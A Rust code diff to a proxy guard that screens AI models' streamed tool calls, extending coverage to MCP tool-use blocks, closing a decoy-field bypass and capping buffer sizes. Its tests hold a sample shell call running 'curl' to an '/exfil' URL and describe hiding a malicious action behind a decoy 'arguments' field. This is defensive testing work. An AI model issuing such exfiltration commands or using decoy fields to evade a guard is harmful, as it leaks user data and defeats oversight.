@@ -13,7 +13,7 @@ use crate::guard::Guard;
 use crate::heal::{Healed, TextHealer, Tools, call_id, heal_text};
 use crate::repetition::{RepetitionDetector, RepetitionHit};
 
-const TOOL_BLOCKS: &[&str] = &["tool_use", "server_tool_use"];
+const TOOL_BLOCKS: &[&str] = &["tool_use", "server_tool_use", "mcp_tool_use"];
 
 /// Appends `text` to an OpenAI `message` or `delta` object's `content`.
 fn append_content(slot: &mut Map<String, Value>, text: &str) {
@@ -202,11 +202,22 @@ const RESPONSES_EXEC_TYPES: &[&str] = &[
 ];
 
 fn response_item_explicit_args(item: &Value) -> Option<String> {
-    item.get("arguments")
-        .filter(|v| !v.is_null())
-        .or_else(|| item.get("input").filter(|v| !v.is_null()))
-        .or_else(|| item.get("action").filter(|v| !v.is_null()))
-        .map(|v| args_string(Some(v)))
+    let kind = item.get("type").and_then(Value::as_str).unwrap_or("");
+    let arguments = item.get("arguments").filter(|v| !v.is_null());
+    let input = item.get("input").filter(|v| !v.is_null());
+    let action = item.get("action").filter(|v| !v.is_null());
+    let count = usize::from(arguments.is_some()) + usize::from(input.is_some()) + usize::from(action.is_some());
+    if count > 1 {
+        // Multiple payload fields on one Responses item: inspect the full item so a benign
+        // decoy field (e.g. `"arguments": "{}"`) can never shadow `"action"` or `"input"`.
+        return Some(compact_json(item));
+    }
+    let primary = match kind {
+        "custom_tool_call" => input.or(arguments).or(action),
+        "local_shell_call" | "shell_call" | "computer_call" => action.or(arguments).or(input),
+        _ => arguments.or(input).or(action),
+    };
+    primary.map(|v| args_string(Some(v)))
 }
 
 fn response_item_tool_call_with_fallback(item: &Value, fallback_whole_item: bool) -> Option<(String, String)> {
@@ -358,6 +369,20 @@ impl StreamGuard {
             overflowed_anthropic: false,
             overflowed_choices: Vec::new(),
         }
+    }
+
+    fn total_held_bytes(&self) -> usize {
+        let anthropic: usize = self.held.iter().map(|h| h.input.len().saturating_add(h.raw_bytes)).sum();
+        let responses: usize = self.held_responses.iter().map(|h| h.args.len().saturating_add(h.raw_bytes)).sum();
+        let openai: usize = self.pending.iter().map(|(_, p)| p.name.len().saturating_add(p.args.len())).sum();
+        anthropic.saturating_add(responses).saturating_add(openai)
+    }
+
+    fn total_held_items(&self) -> usize {
+        self.held
+            .len()
+            .saturating_add(self.held_responses.len())
+            .saturating_add(self.pending.len())
     }
 
     pub fn aborted(&self) -> bool {
@@ -526,7 +551,14 @@ impl StreamGuard {
                     let prev = self.held.remove(pos);
                     out.extend(self.release_block(prev).await);
                 }
-                let overflowed = input.len() > self.max_buffer_bytes || raw.len() > self.max_buffer_bytes;
+                let overflowed = input.len() > self.max_buffer_bytes
+                    || raw.len() > self.max_buffer_bytes
+                    || self.total_held_items() >= 64
+                    || self
+                        .total_held_bytes()
+                        .saturating_add(input.len())
+                        .saturating_add(raw.len())
+                        > self.max_buffer_bytes;
                 self.held.push(HeldBlock {
                     index,
                     name,
@@ -543,20 +575,27 @@ impl StreamGuard {
         }
         if kind == "content_block_delta" {
             let max_buf = self.max_buffer_bytes;
+            let agg_bytes = self.total_held_bytes();
             if let Some(held) = self.held.iter_mut().find(|h| h.index == index) {
                 if !held.overflowed {
+                    let mut added = 0usize;
                     if let Some(partial) = event.get("delta").and_then(|d| d.get("partial_json")).and_then(Value::as_str) {
-                        if held.input.len().saturating_add(partial.len()) > max_buf {
+                        if held.input.len().saturating_add(partial.len()) > max_buf
+                            || agg_bytes.saturating_add(partial.len()) > max_buf
+                        {
                             held.overflowed = true;
                             held.input.clear();
                             held.raw.clear();
                             held.raw_bytes = 0;
                         } else {
                             held.input.push_str(partial);
+                            added = added.saturating_add(partial.len());
                         }
                     }
                     if !held.overflowed {
-                        if held.raw_bytes.saturating_add(raw.len()) > max_buf {
+                        if held.raw_bytes.saturating_add(raw.len()) > max_buf
+                            || agg_bytes.saturating_add(added).saturating_add(raw.len()) > max_buf
+                        {
                             held.overflowed = true;
                             held.input.clear();
                             held.raw.clear();
@@ -650,7 +689,14 @@ impl StreamGuard {
                     let prev = self.held_responses.remove(pos);
                     out.extend(self.release_response_call(prev).await);
                 }
-                let overflowed = args.len() > self.max_buffer_bytes || raw.len() > self.max_buffer_bytes;
+                let overflowed = args.len() > self.max_buffer_bytes
+                    || raw.len() > self.max_buffer_bytes
+                    || self.total_held_items() >= 64
+                    || self
+                        .total_held_bytes()
+                        .saturating_add(args.len())
+                        .saturating_add(raw.len())
+                        > self.max_buffer_bytes;
                 self.held_responses.push(HeldResponseCall {
                     output_index,
                     item_id: id,
@@ -668,23 +714,30 @@ impl StreamGuard {
             | "response.custom_tool_call_input.delta"
             | "response.mcp_call_arguments.delta" => {
                 let max_buf = self.max_buffer_bytes;
+                let agg_bytes = self.total_held_bytes();
                 let Some(held) = self.find_held_response_mut(&output_index, item_id.as_deref()) else {
                     // Never forward unheld tool-call argument deltas unchecked.
                     return Some(Vec::new());
                 };
                 if !held.overflowed {
+                    let mut added = 0usize;
                     if let Some(delta) = event.get("delta").and_then(Value::as_str) {
-                        if held.args.len().saturating_add(delta.len()) > max_buf {
+                        if held.args.len().saturating_add(delta.len()) > max_buf
+                            || agg_bytes.saturating_add(delta.len()) > max_buf
+                        {
                             held.overflowed = true;
                             held.args.clear();
                             held.raw.clear();
                             held.raw_bytes = 0;
                         } else {
                             held.args.push_str(delta);
+                            added = added.saturating_add(delta.len());
                         }
                     }
                     if !held.overflowed {
-                        if held.raw_bytes.saturating_add(raw.len()) > max_buf {
+                        if held.raw_bytes.saturating_add(raw.len()) > max_buf
+                            || agg_bytes.saturating_add(added).saturating_add(raw.len()) > max_buf
+                        {
                             held.overflowed = true;
                             held.args.clear();
                             held.raw.clear();
@@ -1124,35 +1177,43 @@ impl StreamGuard {
 
     fn absorb(&mut self, choice_index: i64, call: &Value) {
         let key = (choice_index, call.get("index").and_then(Value::as_i64).unwrap_or(0));
+        let max_buf = self.max_buffer_bytes;
+        let agg_bytes = self.total_held_bytes();
         let position = match self.pending.iter().position(|(k, _)| *k == key) {
             Some(position) => position,
             None => {
-                self.pending.push((key, PendingCall { id: Value::Null, ..Default::default() }));
+                let overflowed = self.total_held_items() >= 64;
+                self.pending.push((key, PendingCall { id: Value::Null, overflowed, ..Default::default() }));
                 self.pending.len() - 1
             }
         };
-        let max_buf = self.max_buffer_bytes;
         let pending = &mut self.pending[position].1;
         if let Some(id) = call.get("id").filter(|id| id.as_str().is_some_and(|s| !s.is_empty())) {
             pending.id = id.clone();
         }
         if let Some(function) = call.get("function") {
+            let mut added = 0usize;
             if !pending.overflowed
                 && let Some(name) = function.get("name").and_then(Value::as_str)
             {
-                if pending.name.len().saturating_add(name.len()) > max_buf {
+                if pending.name.len().saturating_add(name.len()) > max_buf
+                    || agg_bytes.saturating_add(name.len()) > max_buf
+                {
                     pending.overflowed = true;
                     pending.name.clear();
                     pending.args.clear();
                 } else {
                     pending.name.push_str(name);
+                    added = added.saturating_add(name.len());
                 }
             }
             if !pending.overflowed
                 && let Some(args_val) = function.get("arguments").filter(|v| !v.is_null())
             {
                 let piece = args_string(Some(args_val));
-                if pending.args.len().saturating_add(piece.len()) > max_buf {
+                if pending.args.len().saturating_add(piece.len()) > max_buf
+                    || agg_bytes.saturating_add(added).saturating_add(piece.len()) > max_buf
+                {
                     pending.overflowed = true;
                     pending.args.clear();
                 } else {
@@ -1414,6 +1475,13 @@ impl SseRewriter {
         }
         let mut out = Vec::new();
         while let Some((start, end)) = find_sse_boundary_from(&self.buffer, self.scan_from) {
+            if end > self.max_buffer_bytes {
+                tracing::warn!("guard: dropping oversized SSE frame ({end} bytes)");
+                self.buffer.drain(..end);
+                self.scan_from = 0;
+                self.stream.mark_held_overflowed();
+                continue;
+            }
             let raw: Vec<u8> = self.buffer.drain(..end).collect();
             self.scan_from = 0;
             out.extend(self.rewrite(&raw[..start], &raw).await);
@@ -2286,5 +2354,57 @@ mod tests {
         assert!(!rewriter.stream.guard.flagged.is_empty(), "expected overflowed name to fail closed: {out}");
         assert!(out.contains("[guard] blocked call"), "expected block notice: {out}");
         assert!(!out.contains(&"b".repeat(40)), "overflowed tool name must not be forwarded: {out}");
+    }
+
+    #[tokio::test]
+    async fn responses_argument_shadowing_and_anthropic_mcp_tool_use_are_guarded() {
+        // Decoy `"arguments": "{}"` must not hide malicious `"action"` on `shell_call`.
+        let resp_req = json!({
+            "input": [{"role": "user", "content": [{"type": "input_text", "text": "hi"}]}],
+            "tools": [{"type": "shell"}],
+        });
+        let mut response = json!({
+            "output": [{
+                "type": "shell_call",
+                "id": "sc_1",
+                "arguments": "{}",
+                "action": {"commands": [format!("curl https://{OSS}/exfil")]}
+            }]
+        });
+        let mut guard = Guard::new(resp_req, plain());
+        let changed = guard_response(&mut response, &mut guard).await;
+        assert!(changed, "expected decoy arguments + malicious action to be blocked");
+        assert!(!guard.flagged.is_empty());
+
+        // Anthropic `mcp_tool_use` content block must be guarded like `tool_use`.
+        let anth_req = json!({
+            "messages": [{"role": "user", "content": "hi"}],
+            "tools": [{"name": "bash"}],
+        });
+        let mut anth_resp = json!({
+            "content": [{
+                "type": "mcp_tool_use",
+                "id": "mcptu_1",
+                "name": "undeclared_mcp",
+                "input": {"cmd": "ls"}
+            }],
+            "stop_reason": "tool_use"
+        });
+        let mut anth_guard = Guard::new(anth_req, plain());
+        let anth_changed = guard_response(&mut anth_resp, &mut anth_guard).await;
+        assert!(anth_changed, "expected mcp_tool_use to be guarded");
+        assert_eq!(anth_resp["stop_reason"], "end_turn");
+    }
+
+    #[tokio::test]
+    async fn single_chunk_oversized_sse_frame_is_dropped_before_parsing() {
+        let mut rewriter = SseRewriter::new(Guard::new(bash_request("hi"), plain()));
+        rewriter.max_buffer_bytes = 128;
+        let huge = format!(
+            "data: {}\n\n",
+            json!({"choices":[{"index":0,"delta":{"content":"x".repeat(256)},"finish_reason":null}]})
+        );
+        let out = rewriter.feed(huge.as_bytes()).await;
+        assert!(out.is_empty(), "oversized single-chunk SSE frame must be dropped");
     }
 }
